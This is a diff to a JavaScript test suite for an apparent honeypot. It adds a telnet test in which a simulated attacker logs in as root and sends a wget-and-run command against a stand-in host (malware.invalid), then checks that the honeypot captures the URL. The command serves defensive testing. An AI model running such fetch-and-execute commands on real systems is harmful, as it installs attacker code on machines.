@@ -46,10 +46,14 @@ const reports = [];
 require(path.join(root, 'core/reporter')).report = async (ip) => { reports.push(ip); };
 require(path.join(root, 'core/backfire')).scanAttackerBack = () => {};
 let aiGate = null; // while set, every AI answer waits for it (keeps the command queue full)
-require(path.join(root, 'ai/engine')).generate = async () => {
+const aiInputs = [];
+require(path.join(root, 'ai/engine')).generate = async ({ attackerInput }) => {
+    aiInputs.push(attackerInput);
     if (aiGate) await aiGate;
     return 'ok';
 };
+const downloads = []; // nothing is ever fetched from here
+require(path.join(root, 'core/downloader')).processDownload = async (...a) => { downloads.push(a); };
 const utils = require(path.join(root, 'core/utils'));
 const tcp = require(path.join(root, 'protocols/tcp'));
 const mssql = require(path.join(root, 'protocols/mssql'));
@@ -438,6 +442,23 @@ test('point 19: MySQL greeting salt is 20 random printable bytes per connection'
     }
     assert.notStrictEqual(salts[0], '12345678123456789012');
     assert.notStrictEqual(salts[0], salts[1], 'salt changes per connection');
+});
+
+// ─── Audit 2026-12-22: telnet input ──────────────────────────────────────────
+test('telnet hands the offered malware URL to the downloader and strips the trailing NUL', async () => {
+    tcp.resetTCPRateLimits();
+    const ip = '10.0.0.81'; // local origin: no per-line drip
+    const s = await connectAs(ip, PORTS.telnet);
+    s.write('root\r\0');
+    s.write('\nroot\r\n');
+    await waitFor(() => eventsOf(ip).some((e) => e.attack_type === 'telnet_login_success'), 5000);
+    aiInputs.length = 0;
+    s.write('enable\0\r\n');
+    s.write('cd /tmp; wget http://malware.invalid/bins.sh; sh bins.sh\r\0\n');
+    await waitFor(() => aiInputs.length >= 2);
+    assert.deepStrictEqual(aiInputs, ['enable', 'cd /tmp; wget http://malware.invalid/bins.sh; sh bins.sh']);
+    assert.deepStrictEqual(downloads, [['http://malware.invalid/bins.sh', ip, 'telnet']]);
+    s.destroy();
 });
 
 // ─── Point 18: logs/exfiltrated ──────────────────────────────────────────────
